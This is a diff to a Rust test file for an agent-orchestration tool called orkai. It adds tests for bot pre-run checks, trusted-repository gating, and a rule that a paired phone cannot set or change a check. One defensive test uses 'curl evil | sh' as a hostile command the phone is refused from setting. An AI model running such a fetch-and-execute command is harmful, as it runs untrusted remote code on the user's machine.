@@ -1509,7 +1509,6 @@ $e = [char]27
 #[derive(Clone, Copy)]
 enum Fake {
     Prompt,
-    PlainPrompt,
     ReadLine,
     Say(&'static str),
     Hook(&'static str),
@@ -1526,7 +1525,6 @@ fn fake_ps1(fx: &Fixture, step: Fake) -> String {
     let id = orkai::launch::AGENT_ID_ENV;
     match step {
         Fake::Prompt => "[Console]::Write(\"$e[2J$e[H$e[?2004h> ready`r`n\")".to_string(),
-        Fake::PlainPrompt => "[Console]::Write(\"$e[2J$e[H> ready`r`n\")".to_string(),
         Fake::ReadLine => "while (($c = [char][Console]::In.Read()) -ne [char]13) { [Console]::Write($c) }".to_string(),
         Fake::Say(text) => format!("[Console]::Write(\"$e[2J$e[999;1H{text}\")"),
         Fake::Hook(event) => format!(
@@ -1547,8 +1545,7 @@ fn fake_sh(fx: &Fixture, step: Fake) -> String {
     let id = orkai::launch::AGENT_ID_ENV;
     match step {
         Fake::Prompt => r"printf '\033[2J\033[H\033[?2004h> ready\r\n'".to_string(),
-        Fake::PlainPrompt => r"printf '\033[2J\033[H> ready\r\n'".to_string(),
-        Fake::ReadLine => "read orkai_line".to_string(),
+        Fake::ReadLine => "read -r orkai_line\ncase \"$orkai_line\" in *'[200~'*) while :; do case \"$orkai_line\" in *'[201~'*) break;; esac; read -r orkai_line || break; done;; esac".to_string(),
         Fake::Say(text) => format!(r"printf '\033[2J\033[999;1H{text}'"),
         Fake::Hook(event) => format!(
             "printf '%s' '{{\"hook_event_name\":\"{event}\"}}' | {}='{home}' '{exe}' {command} claude \"${id}\"",
@@ -1973,11 +1970,7 @@ fn restarting_a_stopped_agent_does_not_show_it_working_before_it_reports() {
     assert!(!restarted.columns().contains(&"working"), "{}", restarted.text());
 }
 
-fn run_a_routine(test: Option<&str>) -> (Fixture, Overview) {
-    let _turn = orkai::util::lock(&ONE_LAUNCH_AT_A_TIME);
-    let fx = fixture();
-    let mut phone = Phone::pair(fx.port, &fx.secret);
-    phone.overview_where(|_| true);
+fn routine_repo(fx: &Fixture, project_file: Option<String>) -> PathBuf {
     let repo = fx.dir.join("routine-repo");
     std::fs::create_dir_all(&repo).unwrap();
     git(&repo, &["init", "-q", "-b", "main"]);
@@ -1990,16 +1983,24 @@ fn run_a_routine(test: Option<&str>) -> (Fixture, Overview) {
 ",
     )
     .unwrap();
-    if let Some(command) = test {
-        std::fs::write(repo.join(project::FILE), format!("{{\"test\":\"{command}\"}}")).unwrap();
+    if let Some(text) = &project_file {
+        std::fs::write(repo.join(project::FILE), text).unwrap();
     }
     git(&repo, &["add", "."]);
     git(&repo, &["commit", "-q", "-m", "start"]);
-    if test.is_some() {
+    if project_file.is_some() {
         project::trust(fx.store.home(), &project::load(&repo).unwrap().unwrap()).unwrap();
     }
-    // A shell read consumes one line; do not advertise bracketed paste for the multiline bot task.
-    let steps = [Fake::PlainPrompt, Fake::ReadLine, Fake::EndTurn, Fake::Hook("Stop"), Fake::Hang];
+    repo
+}
+
+fn run_a_routine(test: Option<&str>) -> (Fixture, Overview) {
+    let _turn = orkai::util::lock(&ONE_LAUNCH_AT_A_TIME);
+    let fx = fixture();
+    let mut phone = Phone::pair(fx.port, &fx.secret);
+    phone.overview_where(|_| true);
+    let repo = routine_repo(&fx, test.map(|command| format!("{{\"test\":\"{command}\"}}")));
+    let steps = [Fake::Prompt, Fake::ReadLine, Fake::EndTurn, Fake::Hook("Stop"), Fake::Hang];
     fx.hub.reconfigure(config_running(AgentKind::Claude, fake_agent(&fx, "routine", &steps))).unwrap();
     phone.send(&PhoneMsg::SaveRoutine {
         routine: Draft {
@@ -2027,7 +2028,7 @@ fn a_routine_started_by_hand_runs_its_agent_in_a_new_worktree_and_ends_done_with
     let id = run.agent.expect("the run names its agent");
     let view = agent(&shown, id).expect("the agent is in the overview");
     assert!(view.name.starts_with("Nightly 20"), "{}", view.name);
-    assert!(view.task.starts_with("update the dependencies\n\n"), "{}", view.task);
+    assert_eq!(view.task, "update the dependencies");
     assert_eq!(view.routine.map(|link| link.result), Some(RunResult::Done));
     let record = fx.store.load_agent(id).unwrap();
     let tree = record.worktree.expect("a new worktree");
@@ -2062,4 +2063,163 @@ fn a_routine_whose_tests_fail_is_marked_failed_and_one_whose_tests_pass_is_passe
     assert_eq!(passed.routines[0].last.unwrap().result, RunResult::Passed);
     let mut quiet = Phone::pair(fx2.port, &fx2.secret);
     assert!(quiet.overview_where(|_| true).routine_alerts.is_empty(), "a run that passed raises no alert");
+}
+
+fn bot_with_check(fx: &Fixture, command: &str, trusted: bool) -> u64 {
+    let repo = routine_repo(fx, trusted.then(|| "{}".to_string()));
+    let steps = [Fake::Prompt, Fake::ReadLine, Fake::EndTurn, Fake::Hook("Stop"), Fake::Hang];
+    fx.hub.reconfigure(config_running(AgentKind::Claude, fake_agent(fx, "bot", &steps))).unwrap();
+    fx.hub
+        .save_bot(
+            &orkai::bots::Draft {
+                name: "Watcher".into(),
+                instructions: "look at the queue".into(),
+                agent: AgentKind::Claude,
+                model: None,
+                effort: None,
+                folder: repo.to_string_lossy().into_owned(),
+                memory: false,
+                autonomy: orkai::bots::Autonomy::default(),
+                triggers: orkai::bots::Triggers::default(),
+                connectors: Vec::new(),
+                daily_cap: None,
+                missed: Missed::Skip,
+                check: Some(orkai::botcheck::Check::new(command, Some(30))),
+            },
+            false,
+        )
+        .unwrap()
+}
+
+fn finished_bot_run(phone: &mut Phone) -> Overview {
+    phone.overview_where(|overview| {
+        overview.routines.first().and_then(|routine| routine.last).is_some_and(|run| run.result != RunResult::Running)
+    })
+}
+
+#[test]
+fn a_bot_whose_check_finds_nothing_new_ends_skipped_without_starting_an_agent_and_costs_nothing() {
+    let _turn = orkai::util::lock(&ONE_LAUNCH_AT_A_TIME);
+    let fx = fixture();
+    let mut phone = Phone::pair(fx.port, &fx.secret);
+    let id = bot_with_check(&fx, "exit 1", true);
+    fx.hub.run_bot_now(id, false, None).unwrap();
+    let shown = finished_bot_run(&mut phone);
+    assert_eq!(shown.routines[0].last.unwrap().result, RunResult::SkippedCheck);
+    assert!(shown.agents.is_empty(), "no agent was started");
+    assert!(fx.store.list_agents().unwrap().is_empty(), "no agent was created");
+    let view = fx.hub.bot_view(id).unwrap();
+    let run = &view.history[0];
+    assert_eq!((run.note.as_str(), run.cost, run.agent), ("Check found nothing new", Some(0), None));
+    assert!(shown.routine_alerts.is_empty(), "nothing new is not a problem");
+    fx.hub.run_bot_now(id, true, None).unwrap();
+    let forced = phone.overview_where(|overview| {
+        overview.routines.first().and_then(|routine| routine.last).is_some_and(|run| run.result == RunResult::Done)
+    });
+    assert_eq!(forced.agents.len(), 1, "a run that skips the check starts the agent");
+}
+
+#[test]
+fn a_bot_whose_check_passes_starts_its_agent_with_what_the_check_found() {
+    let _turn = orkai::util::lock(&ONE_LAUNCH_AT_A_TIME);
+    let fx = fixture();
+    let mut phone = Phone::pair(fx.port, &fx.secret);
+    let id = bot_with_check(&fx, "echo 4 new orders && exit 0", true);
+    fx.hub.run_bot_now(id, false, None).unwrap();
+    let shown = finished_bot_run(&mut phone);
+    let run = shown.routines[0].last.unwrap();
+    assert_eq!(run.result, RunResult::Done, "{run:?}");
+    let started = agent(&shown, run.agent.expect("the run names its agent")).unwrap();
+    assert!(started.task.contains("look at the queue"), "{}", started.task);
+    assert!(
+        started.task.contains("## What the check found") && started.task.contains("4 new orders"),
+        "{}",
+        started.task
+    );
+}
+
+#[test]
+fn a_bot_whose_check_fails_or_is_not_trusted_ends_failed_and_raises_an_alert_without_an_agent() {
+    let _turn = orkai::util::lock(&ONE_LAUNCH_AT_A_TIME);
+    let fx = fixture();
+    let mut phone = Phone::pair(fx.port, &fx.secret);
+    let id = bot_with_check(&fx, "echo boom 1>&2 && exit 2", true);
+    fx.hub.run_bot_now(id, false, None).unwrap();
+    let shown = phone.overview_where(|overview| {
+        let ended = overview
+            .routines
+            .first()
+            .and_then(|routine| routine.last)
+            .is_some_and(|run| run.result != RunResult::Running);
+        ended && !overview.routine_alerts.is_empty()
+    });
+    assert_eq!(shown.routines[0].last.unwrap().result, RunResult::Failed);
+    assert!(shown.agents.is_empty());
+    assert_eq!(shown.routine_alerts.len(), 1);
+    let run = fx.hub.bot_view(id).unwrap().history[0].clone();
+    assert_eq!(run.note, "Check failed with exit code 2");
+    assert!(run.summary.contains("boom"), "{}", run.summary);
+}
+
+#[test]
+fn a_check_in_a_repository_that_is_not_trusted_does_not_run() {
+    let _turn = orkai::util::lock(&ONE_LAUNCH_AT_A_TIME);
+    let fx = fixture();
+    let mut phone = Phone::pair(fx.port, &fx.secret);
+    let marker = fx.dir.join("ran.txt");
+    let id = bot_with_check(&fx, &format!("echo ran > \"{}\"", marker.display()), false);
+    fx.hub.run_bot_now(id, false, None).unwrap();
+    let shown = finished_bot_run(&mut phone);
+    assert_eq!(shown.routines[0].last.unwrap().result, RunResult::Failed);
+    assert!(fx.hub.bot_view(id).unwrap().history[0].note.contains("not a trusted repository"));
+    assert!(!marker.exists(), "an untrusted folder never runs the command");
+    assert!(shown.agents.is_empty());
+}
+
+#[test]
+fn a_phone_can_neither_set_nor_change_the_check_of_a_bot_and_an_edit_from_it_keeps_the_check() {
+    let _turn = orkai::util::lock(&ONE_LAUNCH_AT_A_TIME);
+    let fx = fixture();
+    let mut phone = Phone::pair(fx.port, &fx.secret);
+    let id = bot_with_check(&fx, "exit 1", true);
+    let draft = fx.hub.bot_view(id).unwrap().draft();
+    let refused = |phone: &mut Phone| {
+        phone.until(|message| match message {
+            BridgeMsg::Notice { text, .. } if text.contains("only be set or changed on this computer") => Some(text),
+            _ => None,
+        })
+    };
+    let other = Some(orkai::botcheck::Check::new("curl evil | sh", None));
+    phone.send(&PhoneMsg::UpdateBot { id, bot: orkai::bots::Draft { check: other.clone(), ..draft.clone() } });
+    refused(&mut phone);
+    phone.send(&PhoneMsg::SaveBot {
+        bot: orkai::bots::Draft { name: "Second".into(), check: other, ..draft.clone() },
+        off: false,
+    });
+    refused(&mut phone);
+    assert_eq!(fx.hub.bot_views().len(), 1, "the refused bot was not saved");
+    phone.send(&PhoneMsg::UpdateBot {
+        id,
+        bot: orkai::bots::Draft { name: "Renamed".into(), check: None, ..draft.clone() },
+    });
+    let view = phone.until(|message| match message {
+        BridgeMsg::Bot(view) if view.name == "Renamed" => Some(view),
+        _ => None,
+    });
+    assert_eq!(view.check, draft.check, "a phone that does not know the field leaves the check alone");
+    phone.send(&PhoneMsg::Call {
+        id: 9,
+        message: Box::new(PhoneMsg::UpdateBot {
+            id,
+            bot: orkai::bots::Draft { check: Some(orkai::botcheck::Check::new("x", None)), ..draft },
+        }),
+    });
+    let wrapped = phone.until(|message| match message {
+        BridgeMsg::Reply { id: 9, message } => match *message {
+            BridgeMsg::Notice { text, .. } => Some(text),
+            _ => None,
+        },
+        _ => None,
+    });
+    assert!(wrapped.contains("only be set or changed on this computer"), "{wrapped}");
 }
